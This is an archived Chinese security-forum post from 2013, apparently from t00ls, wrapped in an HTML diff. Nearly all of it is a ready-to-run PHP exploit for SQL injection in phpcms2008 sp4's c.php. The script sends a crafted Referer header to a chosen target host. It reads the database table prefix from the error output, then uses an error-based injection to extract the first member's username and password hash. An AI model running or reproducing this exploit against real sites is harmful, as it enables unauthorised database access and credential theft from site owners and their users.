@@ -1,0 +1,218 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>phpcms2008 sp4  注入Exp （保号 我也发个exp）</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>phpcms2008 sp4  注入Exp （保号 我也发个exp）</h1>
+
+<div class="meta">
+
+作者：darkmoon
+
+<br>
+
+发布时间：2013-05-01 22:51:59
+
+<br>
+
+浏览：6350
+
+&nbsp;&nbsp;
+
+评论：58
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">phpcms2008 sp4  注入Exp （保号 我也发个exp）</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-05-01 22:51:59</span>
+<span class="meta_comments"><a href="articles-22634.html#comments">58</a></span>
+                        <span class="meta_author"><a href="members-profile-5440.html" title="darkmoon" rel="author" class="article-meta-data"><i class="fa fa-user"></i>darkmoon</a></span>
+                        <span class="meta_eyes">6350</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">保号 我也发个exp<br>
+ 前段时间 情深哥哥 和西毒二货 都发过了 <br>
+抱着学习的太多 自已也写了一个。。。<div id="code0"><pre><code class="php">&lt;?php<br>
+<br>
+print_r ( "<br>
++---------------------------------------+<br>
+title:phpcms2008 sp4 c.php exploit<br>
+mail:<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="d3e7e3e7eae4eaeae193a2a2fdb0bcbe">[email&nbsp;protected]</a><br>
+blog:[url]www.moonhack.org[/url]<br>
+bbs:[url]www.xinyues.org[/url]<br>
+data:2013.3.28&nbsp; &nbsp; &nbsp; &nbsp; <br>
++---------------------------------------+\n<br>
+" );<br>
+if ($argc &lt; 2) {<br>
+print_r ( "<br>
++---------------------------------------+<br>
+target:<br>
+php $argv[0] [url]www.target.com[/url] <br>
+php $argv[0] [url]www.target.com[/url] /phpcms2008/<br>
++---------------------------------------+\n<br>
+" );<br>
+exit ();<br>
+}<br>
+error_reporting ( E_ALL );<br>
+ini_set ( 'max_execution_time', '0' );<br>
+function send_http($host, $prot, $referer) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $data = "";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $fp = @fsockopen ( $host, $prot, $errno, $errstr, 30 );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if (! $fp) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit ( "$host Connection failed" );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; } else {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; fwrite ( $fp, $referer );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; while ( ! feof ( $fp ) ) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $data .= fgets ( $fp, 128 );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; fclose ( $fp );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return $data;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+}<br>
+$host = $argv [1];<br>
+$prot = "80";<br>
+$patch = isset ( $argv [2] ) ? $argv [2] : "";<br>
+$sql = "fuck'";<br>
+<br>
+$prefix = http ( $host, $prot, $sql, $patch );<br>
+function http($host, $prot, $sql, $patch) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $preg = '/INSERT INTO `(.*)ads_/';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $prefix = '';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $referer = "GET /$patch" . "c.php?id=1 HTTP/1.1\r\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $referer .= "Host: $host\r\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $referer .= "REFERER: $sql\r\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $referer .= "Connection: Close\r\n\r\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $data = send_http ( $host, $prot, $referer );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $data ;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; preg_match ( $preg, $data, $prefix );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if (! $prefix) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; exit ( "fail\r\n" );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print ("prefix:$prefix[1]") ;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return $prefix [1];<br>
+}<br>
+<br>
+$exp = http2 ( $host, $prot, $patch, $prefix );<br>
+function http2($host, $prot, $patch, $prefix) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $preg = '/\'~\'(.*):(.*)\'~1\'/';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $sql2 = $sqlstring = "fuck'),('a','123','123','123',(select 1 from(select count(*),concat((select (select (select concat(0x7e,0x27,username,0x3a,password,0x27,0x7e) from " . $prefix . "member limit 0,1)) from information_schema.tables limit 0,1),floor(rand(0)*2))x from information_schema.tables group by x limit 0,1)a))#";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $referer = "GET /$patch" . "c.php?id=1 HTTP/1.1\r\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $referer .= "Host: $host\r\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $referer .= "REFERER: $sql2\r\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $referer .= "Connection: Close\r\n\r\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $data = send_http ( $host, $prot, $referer );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; preg_match ( $preg, $data, $exp );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if (! $exp) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit ( "fail\r\n" );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return $exp;<br>
+}<br>
+print_r ( "<br>
+success:$host<br>
+username:$exp[1]<br>
+password:$exp[2]<br>
+" );<br>
+?&gt;</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/13050122510f5037a068e99745.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/13050122510f5037a068e99745.jpg" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/54/40_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5440.html"><span>darkmoon</span></a><span class="posts">23篇文章</span><span class="posts">760篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
